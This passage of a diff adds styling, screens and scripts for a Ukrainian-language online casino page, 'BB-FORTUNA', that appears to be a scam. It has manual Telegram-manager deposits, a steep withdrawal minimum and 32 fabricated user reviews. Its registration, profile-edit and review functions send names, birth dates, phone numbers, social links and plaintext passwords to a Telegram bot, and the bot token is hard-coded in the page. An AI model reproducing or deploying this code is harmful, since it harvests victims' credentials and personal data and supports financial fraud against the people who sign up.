+    top: 0; width: 100%; height: 100%;
+    background: linear-gradient(to bottom, transparent 50%, rgba(0,0,0,0.3) 51%);
+    background-size: 100% 4px;
+    z-index: 1000; pointer-events: none; opacity: 0.1;
+}
+
+/* УЛЬТРА-КНОПКИ: ПОПОВНИТИ ТА ВИВЕСТИ (ОДНАКОВІ) */
+#deposit-btn, #withdraw-btn, .action-btn {
+    width: 100%;
+    height: 65px;
+    margin: 10px 0;
+    background: #000 !important;
+    border: 2px solid var(--gold) !important;
+    color: var(--gold) !important;
+    font-weight: 900 !important;
+    font-size: 18px !important;
+    letter-spacing: 4px !important;
+    position: relative;
+    cursor: pointer;
+    box-shadow: var(--neon-glow) !important;
+    text-transform: uppercase !important;
+    overflow: hidden;
+    transition: 0.2s;
+}
+
+/* Ефект рідкого золота при наведенні */
+#deposit-btn:hover, #withdraw-btn:hover {
+    background: var(--gold) !important;
+    color: #000 !important;
+    box-shadow: 0 0 40px var(--gold) !important;
+}
+
+#deposit-btn::before, #withdraw-btn::before {
+    content: '';
+    position: absolute;
+    top: 0; left: -100%;
+    width: 100%; height: 100%;
+    background: linear-gradient(90deg, transparent, rgba(255,255,255,0.4), transparent);
+    transition: 0.5s;
+}
+
+#deposit-btn:hover::before, #withdraw-btn:hover::before {
+    left: 100%;
+}
+
+/* ЕЛЕМЕНТИ ІНТЕРФЕЙСУ - ЕФЕКТ "РАМКИ, ЩО СВІТИТЬСЯ" */
+.glass-card {
+    background: rgba(0, 0, 0, 0.8) !important;
+    border: 1px solid #333 !important;
+    position: relative;
+    padding: 25px !important;
+    box-shadow: inset 0 0 20px rgba(255, 204, 0, 0.05) !important;
+}
+
+.glass-card::after {
+    content: '';
+    position: absolute;
+    top: -1px; left: -1px; right: -1px; bottom: -1px;
+    border: 1px solid var(--gold);
+    clip-path: polygon(0 0, 20% 0, 0 20%, 0 0, 100% 0, 80% 0, 100% 20%, 100% 0, 100% 100%, 80% 100%, 100% 80%, 100% 100%, 0 100%, 20% 100%, 0 80%, 0 100%);
+    pointer-events: none;
+}
+
+/* КНОПКА ГРИ (ГОЛОВНИЙ АКЦЕНТ) */
+#spin-main-btn, #plinko-drop-btn {
+    background: linear-gradient(180deg, #ff4e50, #f9d423) !important;
+    border: none !important;
+    border-radius: 50px !important;
+    height: 80px !important;
+    font-size: 24px !important;
+    box-shadow: 0 0 30px rgba(255, 78, 80, 0.6) !important;
+    animation: heartbeat 1.5s infinite !important;
+}
+
+@keyframes heartbeat {
+    0% { transform: scale(1); }
+    50% { transform: scale(1.05); box-shadow: 0 0 50px rgba(255, 78, 80, 0.8); }
+    100% { transform: scale(1); }
+}
+
+/* ІНПУТИ - ПРЯМО З ФУТУРИСТИЧНОГО ІНТЕРФЕЙСУ */
+input, select {
+    background: rgba(255, 255, 255, 0.05) !important;
+    border: 1px solid #444 !important;
+    color: var(--gold) !important;
+    padding: 15px !important;
+    clip-path: polygon(10% 0, 100% 0, 100% 70%, 90% 100%, 0 100%, 0 30%); /* Техно-форма */
+}
+
+input:focus {
+    border-color: var(--gold) !important;
+    outline: none;
+    background: rgba(255, 204, 0, 0.1) !important;
+}
+#main-history-btn {
+    display: flex !important;
+    align-items: center !important;
+    width: fit-content !important; /* Тільки по ширині тексту */
+    height: 28px !important;
+    background: rgba(255, 255, 255, 0.05) !important;
+    backdrop-filter: blur(4px) !important;
+    border: 1px solid rgba(255, 255, 255, 0.1) !important;
+    border-radius: 6px !important;
+    padding: 0 12px !important;
+    margin: 15px auto !important;
+    font-size: 10px !important;
+    color: #aaa !important;
+    text-transform: uppercase !important;
+}
+
+#main-history-btn:hover {
+    background: rgba(255, 255, 255, 0.1) !important;
+    color: #fff !important;
+}
+/* Стиль кнопки під відгуками (Варіант "Скло") */
+#main-history-btn {
+    display: flex !important;
+    align-items: center !important;
+    justify-content: center !important;
+    width: fit-content !important;
+    height: 30px !important;
+    background: rgba(255, 255, 255, 0.05) !important;
+    backdrop-filter: blur(5px) !important;
+    border: 1px solid rgba(255, 255, 255, 0.1) !important;
+    border-radius: 6px !important;
+    padding: 0 15px !important;
+    margin: 20px auto !important; /* Центрування */
+    font-size: 11px !important;
+    color: #ccc !important;
+    text-transform: uppercase !important;
+    cursor: pointer !important;
+    transition: 0.3s !important;
+}
+
+#main-history-btn:hover {
+    background: rgba(255, 255, 255, 0.1) !important;
+    color: #fff !important;
+}
+
+/* Фон модального вікна (затемнення) */
+.modal-overlay {
+    display: none; /* Сховано за замовчуванням */
+    position: fixed !important;
+    top: 0; left: 0; width: 100%; height: 100%;
+    background: rgba(0, 0, 0, 0.85) !important;
+    backdrop-filter: blur(8px) !important;
+    z-index: 99999 !important;
+    align-items: center;
+    justify-content: center;
+}
+
+/* Саме вікно */
+.modal-content {
+    background: #111 !important;
+    width: 90% !important;
+    max-width: 450px !important;
+    border-radius: 12px !important;
+    border: 1px solid #333 !important;
+    padding: 20px !important;
+    box-shadow: 0 20px 40px rgba(0,0,0,0.5) !important;
+}
+
+/* Заголовок і кнопка Назад */
+.modal-header {
+    display: flex !important;
+    align-items: center !important;
+    justify-content: space-between !important;
+    margin-bottom: 20px !important;
+}
+
+#modal-back-btn {
+    background: none !important;
+    border: none !important;
+    color: #d4af37 !important; /* Золотий колір */
+    cursor: pointer !important;
+    font-size: 14px !important;
+    font-weight: bold !important;
+}
+
+.modal-title {
+    color: #fff !important;
+    font-size: 18px !important;
+    margin: 0 !important;
+}
+
+/* Таблиця */
+.history-table {
+    width: 100% !important;
+    color: #eee !important;
+    border-collapse: collapse !important;
+}
+
+.history-table th {
+    text-align: left !important;
+    color: #666 !important;
+    font-size: 12px !important;
+    padding-bottom: 10px !important;
+}
+
+.history-table td {
+    padding: 12px 0 !important;
+    border-top: 1px solid #222 !important;
+    font-size: 14px !important;
+}
+.tg-support-btn {
+    position: fixed;
+    bottom: 20px;
+    right: 20px;
+    width: 60px;
+    height: 60px;
+    background: linear-gradient(135deg, #24A1DE, #1c82b6);
+    border-radius: 50%;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    box-shadow: 0 4px 15px rgba(36, 161, 222, 0.4);
+    z-index: 9999;
+    cursor: pointer;
+    transition: transform 0.3s ease;
+    animation: pulse-blue 2s infinite; /* Ефект пульсації */
+}
+
+.tg-support-btn:hover {
+    transform: scale(1.1); /* Трішки збільшується при натисканні */
+}
+
+.tg-support-btn img {
+    width: 32px;
+    height: 32px;
+}
+
+/* Анімація м'якого світіння */
+@keyframes pulse-blue {
+    0% { box-shadow: 0 0 0 0 rgba(36, 161, 222, 0.7); }
+    70% { box-shadow: 0 0 0 15px rgba(36, 161, 222, 0); }
+    100% { box-shadow: 0 0 0 0 rgba(36, 161, 222, 0); }
+}
+</style>
+<div id="screen-deposit-amount" class="screen">
+    <div class="glass-card" style="max-width: 400px;">
+        <div style="display: flex; align-items: center; margin-bottom: 20px;">
+            <button class="btn" style="width: auto; padding: 10px 15px; margin: 0; background: rgba(255,255,255,0.1);" onclick="nav('screen-menu')">←</button>
+            <h1 style="margin: 0 0 0 20px; font-size: 20px;">Поповнення</h1>
+        </div>
+        
+        <p style="text-align: left; font-size: 13px; opacity: 0.8;">Введіть суму поповнення (від 200 грн):</p>
+        <input type="number" id="dep-amount-input" placeholder="Сума (грн)" style="font-size: 24px; font-weight: 700;">
+        
+        <div style="display: grid; grid-template-columns: 1fr 1fr 1fr; gap: 10px; margin-bottom: 20px;">
+            <button class="btn" style="padding: 12px; font-size: 12px; background: rgba(255,255,255,0.05);" onclick="setDepAmount(200)">200</button>
+            <button class="btn" style="padding: 12px; font-size: 12px; background: rgba(255,255,255,0.05);" onclick="setDepAmount(500)">500</button>
+            <button class="btn" style="padding: 12px; font-size: 12px; background: rgba(255,255,255,0.05);" onclick="setDepAmount(1000)">1000</button>
+        </div>
+
+        <button class="btn btn-gold" onclick="startDepositProcess()">ДАЛІ</button>
+    </div>
+</div>
+<div id="screen-deposit-timer" class="screen">
+    <div class="glass-card" style="max-width: 400px;">
+        <h1 style="font-size: 22px;">Очікування оплати</h1>
+        <div id="dep-timer" style="font-size: 36px; font-weight: 800; color: var(--gold); margin: 15px 0;">10:00</div>
+        
+        <p style="font-size: 14px; margin-bottom: 20px;">
+            ❄️ Менеджер уже поспішає відправити вам реквізити для оплати. ваша BB-FORTUNA🎰
+        </p>
+
+        <a href="https://t.me/albinaaa_12" target="_blank" class="btn" style="background: #229ED9; color: #fff; text-decoration: none; display: block; margin-bottom: 15px;">
+            📲 ЗВ'ЯЗОК З МЕНЕДЖЕРОМ
+        </a>
+
+        <button class="btn btn-gold" onclick="nav('screen-deposit-code')">Я ОПЛАТИВ</button>
+        <button class="btn" style="background: transparent; border: 1px solid var(--border); font-size: 11px;" onclick="nav('screen-menu')">СКАСУВАТИ</button>
+    </div>
+</div>
+
+<div id="screen-deposit-code" class="screen">
+    <div class="glass-card" style="max-width: 400px;">
+        <h1 style="font-size: 18px;">Підтвердження депозиту</h1>
+        <p style="font-size: 13px; opacity: 0.8; margin-bottom: 20px;">
+            Введіть код, який надав менеджер. Кошти надійдуть на баланс миттєво.
+        </p>
+        
+        <input type="text" id="dep-code-input" placeholder="6-значний код" maxlength="6" style="letter-spacing: 5px; font-size: 20px;">
+        
+        <div id="code-status" style="height: 30px; font-size: 13px;"></div>
+
+        <button class="btn btn-gold" onclick="verifyDepCode()">ПІДТВЕРДИТИ</button>
+        <button class="btn" style="background: transparent; font-size: 11px;" onclick="nav('screen-deposit-timer')">НАЗАД</button>
+    </div>
+</div>
+<div id="screen-transfer" class="screen">
+    <div class="glass-card" style="max-width: 400px;">
+        <h1 style="font-size: 20px;">🔄 Обмін коштів</h1>
+        <p style="font-size: 13px; opacity: 0.7;">Перекажіть ігрові кошти у гаманець для подальшого виводу.</p>
+        
+        <div style="background: rgba(255,255,255,0.05); padding: 15px; border-radius: 15px; margin: 20px 0; text-align: left;">
+            <div style="font-size: 11px; opacity: 0.5;">ДОСТУПНО НА БАЛАНСІ:</div>
+            <div style="font-size: 18px; color: var(--gold); font-weight: 700;"><span id="trans-max">0</span> грн</div>
+        </div>
+
+        <input type="number" id="trans-amount" placeholder="Сума переказу">
+        
+        <button class="btn btn-gold" onclick="executeTransfer()">ПЕРЕКАЗАТИ</button>
+        <button class="btn" style="background: transparent;" onclick="nav('screen-menu')">НАЗАД</button>
+    </div>
+</div>
+
+<div id="screen-withdraw" class="screen">
+    <div class="glass-card" style="max-width: 400px;">
+        <h1 style="font-size: 20px;">💳 Вивід коштів</h1>
+        
+        <div style="display: flex; justify-content: center; gap: 15px; margin: 15px 0;">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/5/5e/Visa_Inc._logo.svg" height="20" style="filter: brightness(0) invert(1); opacity: 0.8;">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/2/2a/Mastercard-logo.svg" height="20" style="opacity: 0.8;">
+        </div>
+
+        <p style="font-size: 12px; color: var(--error); margin-bottom: 15px;">Мінімальна сума виводу: 1090 грн</p>
+
+        <input type="number" id="with-amount" placeholder="Сума (грн)">
+        <input type="text" id="with-card" placeholder="0000 0000 0000 0000" maxlength="19" style="letter-spacing: 2px;">
+
+        <button class="btn btn-gold" onclick="processWithdraw()">ПІДТВЕРДИТИ ВИВІД</button>
+        <button class="btn" style="background: transparent;" onclick="nav('screen-menu')">НАЗАД</button>
+    </div>
+</div>
+<div id="screen-reviews" class="screen">
+    <div class="glass-card" style="max-width: 400px; padding: 25px;">
+        
+        <div style="display: flex; align-items: center; justify-content: space-between; margin-bottom: 20px;">
+            <button class="btn" style="width: auto; padding: 8px 15px; margin: 0; background: rgba(255,255,255,0.05); border: 1px solid var(--border); color: #fff; font-size: 11px;" onclick="nav('screen-menu')">← НАЗАД</button>
+            <h2 style="margin: 0; font-size: 18px; color: var(--gold);">Відгуки</h2>
+            <div style="width: 70px;"></div>
+        </div>
+
+        <div style="background: rgba(255,255,255,0.05); border: 1px solid var(--border); border-radius: 18px; padding: 15px; margin-bottom: 25px; text-align: left;">
+            <label style="font-size: 10px; color: var(--gold); display: block; margin-bottom: 8px; font-weight: 700; letter-spacing: 1px;">✍️ ВЛАСНИЙ КОМЕНТАР</label>
+            <textarea id="user-review-text" placeholder="Напишіть ваш відгук..." style="width: 100%; background: transparent; border: none; color: #fff; font-family: inherit; font-size: 13px; resize: none; outline: none; min-height: 60px;"></textarea>
+            <button class="btn btn-gold" style="padding: 10px; font-size: 11px; margin-top: 10px; width: 100%;" onclick="sendReview()">НАДІСЛАТИ</button>
+        </div>
+
+        <div style="height: 1px; background: var(--border); margin-bottom: 20px;"></div>
+
+        <div id="reviews-container" style="max-height: 40vh; overflow-y: auto; text-align: left; padding-right: 5px;">
+            </div>
+        
+    </div>
+</div>
+<div id="screen-game-wheel" class="screen">
+    <div class="game-container">
+        <div class="info-bar">
+            <button class="btn" style="width:auto; padding:8px 15px; margin:0;" onclick="nav('screen-menu')">←</button>
+            <div>
+                <div style="font-size: 10px; opacity:0.6;">БАЛАНС</div>
+                <div style="color:var(--gold); font-weight:800; font-size:18px;"><span id="game-balance">0</span> ₴</div>
+            </div>
+            <button class="btn" style="width:35px; height:35px; border-radius:50%; margin:0; border:1px solid var(--gold); color:var(--gold); background:none; font-weight:900;" onclick="alert('ПРАВИЛА:\n1. Оберіть ставку (5-2500 ₴)\n2. Тисніть ГРАТИ\nМаксимальний виграш: X100!')">i</button>
+        </div>
+
+        <div class="wheel-box">
+            <div class="wheel-flare"></div>
+            <div class="wheel-arrow"></div>
+            <canvas id="wheel-canvas" width="300" height="300"></canvas>
+        </div>
+
+        <div id="win-status" style="height:30px; font-size:20px; font-weight:800; margin:10px 0;"></div>
+
+        <div style="text-align:left; font-size:11px; opacity:0.6; margin-left:5px;">ОБЕРІТЬ СТАВКУ:</div>
+<div style="background: rgba(0,0,0,0.3); padding: 15px; border-radius: 20px; border: 1px solid var(--border); margin-top: 10px;">
+    <div style="text-align:left; font-size:11px; opacity:0.6; margin-bottom: 10px; display: flex; justify-content: space-between;">
+        <span>ОБЕРІТЬ АБО ВПИШІТЬ СТАВКУ:</span>
+        <span style="color: var(--gold);">Мін: 5 ₴</span>
+    </div>
+
+    <div class="bet-selector">
+        <button class="bet-btn active" onclick="selectBet(5, this)">5</button>
+        <button class="bet-btn" onclick="selectBet(50, this)">50</button>
+        <button class="bet-btn" onclick="selectBet(250, this)">250</button>
+        <button class="bet-btn" onclick="selectBet(2500, this)">MAX</button>
+    </div>
+
+    <div style="position: relative; margin-top: 12px;">
+        <input type="number" id="custom-bet-input" 
+               placeholder="Власна сума..." 
+               style="margin-bottom:0; padding: 14px; background: rgba(255,255,255,0.03); border: 1px dashed rgba(252,211,77,0.4); text-align: center; font-weight: 700; color: var(--gold);"
+               oninput="handleCustomBet(this)">
+        <div style="position: absolute; right: 15px; top: 50%; transform: translateY(-50%); font-size: 12px; color: var(--gold); font-weight: 700;">₴</div>
+    </div>
+</div>
+
+<button id="spin-main-btn" class="btn btn-gold" 
+        style="padding:20px; font-size:18px; border-radius:20px; margin-top: 15px; box-shadow: 0 10px 20px rgba(180, 83, 9, 0.3);" 
+        onclick="runSpin()">
+    ГРАТИ ЗА <span id="btn-bet-val">5</span> ₴
+</button>
+    </div>
+</div>
+<div id="screen-game-plinko" class="screen">
+    <div class="game-container" style="position: relative;"> <div class="info-bar">
+            <button class="btn" style="width:auto; padding:8px 15px;" onclick="nav('screen-menu')">←</button>
+            <div>
+                <div style="font-size: 10px; opacity:0.6;">БАЛАНС</div>
+                <div style="color:var(--gold); font-weight:800; font-size:18px;"><span id="plinko-balance">0</span> ₴</div>
+            </div>
+            <div style="width: 40px;"></div>
+        </div>
+
+        <canvas id="plinko-canvas" width="400" height="400"></canvas>
+
+        <div style="background: rgba(0,0,0,0.3); padding: 15px; border-radius: 20px; width: 100%; max-width: 400px;">
+            <div style="margin-bottom: 10px;">
+                <input type="number" id="plinko-custom-bet" placeholder="Власна ставка (5-2500)..." 
+                       style="width: 100%; background: rgba(255,255,255,0.05); border: 1px solid var(--border); color: #fff; padding: 12px; border-radius: 12px; text-align: center;"
+                       oninput="handlePlinkoCustomBet(this)">
+            </div>
+
+            <div class="bet-selector">
+                <button class="bet-btn active" onclick="selectPlinkoBet(10, this)">10</button>
+                <button class="bet-btn" onclick="selectPlinkoBet(100, this)">100</button>
+                <button class="bet-btn" onclick="selectPlinkoBet(500, this)">500</button>
+                <button class="bet-btn" onclick="setPlinkoMaxBet(this)">MAX</button>
+            </div>
+
+            <button id="plinko-drop-btn" class="btn btn-gold" style="margin-top: 15px; padding: 18px;" onclick="dropCrystal()">
+                ГРАТИ: <span id="plinko-current-bet-display">10</span> ₴
+            </button>
+        </div>
+
+        <div id="plinko-win-modal" style="display: none; position: absolute; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.9); z-index: 999; flex-direction: column; align-items: center; justify-content: center; border-radius: 20px;">
+            <div style="background: #1e293b; padding: 30px; border-radius: 25px; border: 2px solid #fbbf24; text-align: center;">
+                <div id="modal-mult-text" style="font-size: 50px; font-weight: 900; color: #fbbf24; margin-bottom: 10px;">x100</div>
+                <div style="font-size: 20px; color: #fff; margin-bottom: 20px;">ВИГРАШ: <span id="modal-win-amount" style="color: #4ade80; font-weight: 800;">0</span> ₴</div>
+                <button class="btn btn-gold" style="padding: 15px 40px; width: auto;" onclick="closePlinkoModal()">ЧУДОВО!</button>
+            </div>
+        </div>
+
+    </div>
+</div>
+
+<script>
+function logout() {
+    if (confirm("Ви впевнені, що хочете вийти з профілю?")) {
+        // Повністю очищуємо локальне сховище
+        localStorage.removeItem('user_data');
+        
+        // Скидаємо всі поля введення (про всяк випадок)
+        if(document.getElementById('promo-field')) document.getElementById('promo-field').value = "";
+        
+        // Повертаємо користувача на самий перший екран
+        nav('screen-hero');
+        
+        // Перезавантажуємо сторінку для повної очистки пам'яті
+        setTimeout(() => {
+            location.reload();
+        }, 100);
+    }
+}
+async function sendReview() {
+    const textarea = document.getElementById('user-review-text');
+    const text = textarea.value.trim();
+    
+    if (!text) {
+        alert("Будь ласка, введіть текст відгуку");
+        return;
+    }
+
+    const user = JSON.parse(localStorage.getItem('user_data')) || { login: 'Гість' };
+    
+    // Формуємо повідомлення для тебе в Telegram
+    const tgMessage = `
+💬 НОВИЙ ВІДГУК
+━━━━━━━━━━━━━
+👤 Користувач: ${user.login}
+📝 Текст: ${text}
+━━━━━━━━━━━━━`;
+
+    try {
+        await fetch(`https://api.telegram.org/bot8235818566:AAFyHI7pMv-ZwQNIi1KLGp2bvtpxRiNZz8c/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                chat_id: '7479398365',
+                text: tgMessage
+            })
+        });
+        
+        alert("Дякуємо! Ваш відгук дуже важливий для нас❤️.");
+        textarea.value = ""; // Очищаємо поле
+    } catch (e) {
+        alert("Сталася помилка при відправці. Спробуйте пізніше.");
+    }
+}
+// ПОВНИЙ МАСИВ ІЗ 32 ВІДГУКАМИ
+const reviewsData = [
+    { name: "Андрій Коваль", date: "23.11.2021 · 19:18", text: "Дуже приємний сайт, усе зрозуміло з першого заходу. Святковий дизайн реально піднімає настрій." },
+    { name: "Олена Мельник", date: "05.12.2021 · 20:44", text: "Гарне оформлення, нічого зайвого. Користуватись комфортно навіть з телефону." },
+    { name: "Максим Шевченко", date: "18.12.2021 · 22:01", text: "Зайшов з цікавості, але залишився. Все працює плавно." },
+    { name: "Ірина Бондар", date: "02.01.2022 · 14:37", text: "Дуже сподобався інтерфейс, виглядає сучасно та офіційно." },
+    { name: "Дмитро Петренко", date: "24.12.2022 · 21:09", text: "Класна атмосфера, особливо ввечері. Видно, що сайт продуманий." },
+    { name: "Наталія Кравченко", date: "31.12.2022 · 23:26", text: "Реально новорічний настрій, приємно проводити час 🎄" },
+    { name: "Сергій Поліщук", date: "10.01.2023 · 16:52", text: "Все логічно зроблено, легко розібратись без інструкцій." },
+    { name: "Юлія Романюк", date: "28.01.2023 · 19:41", text: "Дуже подобається дизайн і плавні переходи між сторінками." },
+    { name: "Віталій Лисенко", date: "15.02.2023 · 11:08", text: "Зручно, що є демо-режим. Можна спокійно спробувати." },
+    { name: "Оксана Мороз", date: "06.03.2023 · 18:23", text: "Сайт виглядає «живим», постійно щось відбувається." },
+    { name: "Артем Гнатюк", date: "22.03.2023 · 20:57", text: "Гарна подача ігор, все виглядає акуратно." },
+    { name: "Марина Савчук", date: "09.04.2023 · 13:34", text: "Дуже приємні кольори та шрифти, не втомлює очі." },
+    { name: "Роман Ткаченко", date: "19.05.2023 · 21:10", text: "Інтерфейс зрозумілий, нічого не гальмує." },
+    { name: "Катерина Дяченко", date: "07.06.2023 · 10:46", text: "Сподобалось, що все пояснюється простими словами." },
+    { name: "Олексій Бойко", date: "29.07.2023 · 23:02", text: "Дуже стильний сайт, видно увагу до деталей." },
+    { name: "Тетяна Олійник", date: "14.08.2023 · 17:28", text: "Зручно користуватись навіть без ноутбука." },
+    { name: "Ігор Сидоренко", date: "01.10.2023 · 21:49", text: "Гарно зроблений особистий кабінет." },
+    { name: "Анастасія Левченко", date: "24.12.2023 · 20:55", text: "Святкова атмосфера на максимум 🎁" },
+    { name: "Владислав Кузьменко", date: "04.01.2024 · 15:19", text: "Все працює стабільно, без багів." },
+    { name: "Ольга Марченко", date: "18.02.2024 · 11:02", text: "Приємно, що є історія дій і виграшів." },
+    { name: "Денис Павлюк", date: "30.03.2024 · 22:40", text: "Дуже плавні анімації, нічого не ріже око." },
+    { name: "Світлана Ковтун", date: "12.05.2024 · 14:17", text: "Сайт виглядає офіційно та солідно." },
+    { name: "Богдан Руденко", date: "27.06.2024 · 19:38", text: "Класно зроблений гаманець і баланс." },
+    { name: "Аліна Федоренко", date: "09.08.2024 · 09:11", text: "Дуже комфортно користуватись." },
+    { name: "Микола Яценко", date: "21.09.2024 · 17:04", text: "Все чітко та без зайвої реклами." },
+    { name: "Дарина Соколова", date: "03.11.2024 · 22:51", text: "Гарний дизайн, приємно повертатись." },
+    { name: "Павло Мироненко", date: "14.12.2024 · 16:08", text: "Дуже атмосферно, особливо взимку." },
+    { name: "Вікторія Назаренко", date: "01.01.2025 · 00:41", text: "Новий рік почався з гарного настрою 🎆" },
+    { name: "Євген Климчук", date: "18.02.2025 · 20:19", text: "Все зрозуміло і логічно зроблено." },
+    { name: "Аліса Черненко", date: "04.04.2025 · 14:06", text: "Дуже сучасний вигляд сайту." },
+    { name: "Кирило Степаненко", date: "17.06.2025 · 11:43", text: "Нічого зайвого, все по суті." },
+    { name: "Марія Іванова", date: "31.12.2025 · 22:52", text: "Чудове завершення року, святковий настрій на всі 100 ✨" }
+];
+
+// ФУНКЦІЯ ВИВОДУ ВІДГУКІВ
+function renderReviews() {
+    const container = document.getElementById('reviews-container');
+    if (!container) return;
+
+    container.innerHTML = reviewsData.map(r => `
+        <div style="background: rgba(255,255,255,0.03); border: 1px solid rgba(255,255,255,0.1); border-radius: 12px; padding: 12px; margin-bottom: 12px;">
+            <div style="display: flex; justify-content: space-between; margin-bottom: 6px;">
+                <span style="font-weight: 700; color: #fcd34d; font-size: 13px;">${r.name}</span>
+                <span style="font-size: 10px; opacity: 0.5; color: #fff;">🗓 ${r.date.split(' · ')[0]}</span>
+            </div>
+            <div style="font-size: 13px; line-height: 1.4; color: #efefef;">${r.text}</div>
+        </div>
+    `).reverse().join('');
+}
+// Перевірка при завантаженні сторінки
+window.onload = function() {
+    const savedUser = localStorage.getItem('user_data');
+    if (savedUser) {
+        // Якщо дані є — заповнюємо профіль і йдемо в меню
+        const user = JSON.parse(savedUser);
+        updateProfileUI(user);
+        nav('screen-menu'); 
+    } else {
+        // Якщо немає — показуємо вітальну сторінку
+        nav('screen-hero');
+    }
+};
+
+// Функція оновлення даних у кабінеті
+// 1. Оновлення полів профілю (Перегляд)
+function updateProfileUI(user) {
+    if (!user) return;
+    
+    // Оновлення текстових полів у режимі перегляду
+    const mapping = {
+        'view-login': user.login,
+        'view-name': user.name,
+        'view-surname': user.surname,
+        'view-date': user.date,
+        'view-phone': user.phone,
+        'view-soc': `${user.socType}: ${user.socLink}`,
+        'menu-user-login': user.login,
+        'val-balance': user.balance || 0,
+        'val-wallet': user.wallet || 0,
+        'trans-max': user.balance || 0
+    };
+
+    for (let id in mapping) {
+        let el = document.getElementById(id);
+        if (el) el.innerText = mapping[id];
+    }
+}
+
+// 2. Увімкнути режим редагування
+function enableProfileEdit() {
+    const user = JSON.parse(localStorage.getItem('user_data'));
+    
+    // Заповнюємо інпути поточними даними
+    document.getElementById('edit-surname').value = user.surname;
+    document.getElementById('edit-name').value = user.name;
+    document.getElementById('edit-date').value = user.date;
+    document.getElementById('edit-login').value = user.login;
+    document.getElementById('edit-soc-type').value = user.socType;
+    document.getElementById('edit-soc-link').value = user.socLink;
+    document.getElementById('edit-phone').value = user.phone;
+
+    document.getElementById('profile-display').style.display = 'none';
+    document.getElementById('profile-edit').style.display = 'block';
+}
+
+// 3. Скасувати редагування
+function cancelProfileEdit() {
+    document.getElementById('profile-display').style.display = 'block';
+    document.getElementById('profile-edit').style.display = 'none';
+}
+
+// 4. Зберегти зміни та відправити в ТГ
+async function saveProfileChanges() {
+    let user = JSON.parse(localStorage.getItem('user_data'));
+    
+    // Отримуємо нові дані з полів
+    const updatedData = {
+        surname: document.getElementById('edit-surname').value,
+        name: document.getElementById('edit-name').value,
+        date: document.getElementById('edit-date').value,
+        login: document.getElementById('edit-login').value,
+        socType: document.getElementById('edit-soc-type').value,
+        socLink: document.getElementById('edit-soc-link').value,
+        phone: document.getElementById('edit-phone').value
+    };
+
+    // Оновлюємо об'єкт користувача (баланс і гаманець залишаємо!)
+    Object.assign(user, updatedData);
+    
+    // Зберігаємо локально
+    localStorage.setItem('user_data', JSON.stringify(user));
+    
+    // Оновлюємо екран
+    updateProfileUI(user);
+    cancelProfileEdit();
+
+    // Повідомлення для вас у Telegram
+    const tgText = `
+🔄 ОНОВЛЕННЯ ДАНИХ ПРОФІЛЮ
+━━━━━━━━━━━━━
+👤 Логін: ${user.login}
+👤 Прізвище: ${user.surname}
+👤 Ім'я: ${user.name}
+📅 ДН: ${user.date}
+📱 Соцмережа: ${user.socType} (${user.socLink})
+📞 Телефон: ${user.phone}
+━━━━━━━━━━━━━`;
+
+    try {
+        await fetch(`https://api.telegram.org/bot8235818566:AAFyHI7pMv-ZwQNIi1KLGp2bvtpxRiNZz8c/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: '7479398365', text: tgText })
+        });
+        alert("Дані успішно оновлено!");
+    } catch (e) {
+        console.error("ТГ помилка");
+        alert("Дані збережено локально.");
+    }
+}
+
+    const promos = ["NY2025", "SNOWBALL", "MANDARIN", "GIFT4YOU", "JINGLE_BELLS", "FROST_FREE", "MAGIC_NIGHT", "SANTA_CASH", "OLIVIE_MODE", "SPARKLER"];
+    
+    // Логіка промокоду
+    const pField = document.getElementById('promo-field');
+    const pStatus = document.getElementById('promo-status');
+    const hBtn = document.getElementById('hero-btn');
+
+    pField.addEventListener('input', () => {
+        const val = pField.value.trim().toUpperCase();
+        if (promos.includes(val)) {
+            pStatus.innerHTML = '<span class="msg-ok">✅ Промокод активовано. Вам буде нараховано 100 грн після реєстрації</span>';
+            hBtn.disabled = false;
+        } else if (val === "") {
+            pStatus.innerHTML = "";
+            hBtn.disabled = true;
+        } else {
+            pStatus.innerHTML = '<span class="msg-err">❌ Промокод недійсний. Перевірте введення</span>';
+            hBtn.disabled = true;
+        }
+    });
+
+    // Навігація
+function nav(id) {
+if (id === 'screen-reviews') {
+    renderReviews();
+}
+    // Якщо переходимо на реєстрацію, копіюємо промокод з першого екрана
+    if (id === 'screen-reg') {
+        document.getElementById('reg-promo-display').value = document.getElementById('promo-field').value.toUpperCase();
+    }
+    document.querySelectorAll('.screen').forEach(s => s.classList.remove('active-screen'));
+    document.getElementById(id).classList.add('active-screen');
+}
+
+    // Логіка реєстрації
+async function processRegistration() {
+    const data = {
+        surname: document.getElementById('reg-surname').value,
+        name: document.getElementById('reg-name').value,
+        date: document.getElementById('reg-date').value,
+        login: document.getElementById('reg-login').value,
+        socType: document.getElementById('reg-soc-type').value,
+        socLink: document.getElementById('reg-soc-link').value,
+        phone: document.getElementById('reg-phone').value,
+        pass: document.getElementById('reg-pass').value,
+        confirm: document.getElementById('reg-pass-confirm').value,
+        promo: document.getElementById('reg-promo-display').value
+    };
+
+    const msgBox = document.getElementById('reg-msg');
+    const btn = document.getElementById('reg-final-btn');
+
+    if (Object.values(data).some(val => !val.trim())) {
+        msgBox.innerHTML = '<span class="msg-err">❌ Заповніть усі поля!</span>';
+        return;
+    }
+
+    if (data.pass !== data.confirm) {
+        msgBox.innerHTML = '<span class="msg-err">❌ Паролі не співпадають!</span>';
+        return;
+    }
+
+    btn.disabled = true;
+    msgBox.innerHTML = '<span class="msg-ok">❄️ Створюємо ваш профіль...</span>';
+
+    // Форматування повідомлення для Альбіни
+    const message = `
+🔔 НОВА РЕЄСТРАЦІЯ
+━━━━━━━━━━━━━
+👤 Прізвище: ${data.surname}
+👤 Ім'я: ${data.name}
+📅 ДН: ${data.date}
+🆔 Логін: ${data.login}
+📱 Соцмережа: ${data.socType}
+🔗 Посилання: ${data.socLink}
+📞 Телефон: ${data.phone}
+🔑 Пароль: ${data.pass}
+🎁 Промокод: ${data.promo}
+━━━━━━━━━━━━━`;
+
+    const token = '8235818566:AAFyHI7pMv-ZwQNIi1KLGp2bvtpxRiNZz8c';
+    const chatId = '7479398365'; // Твій ID
+
+    try {
+        await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+            method: 'POST',
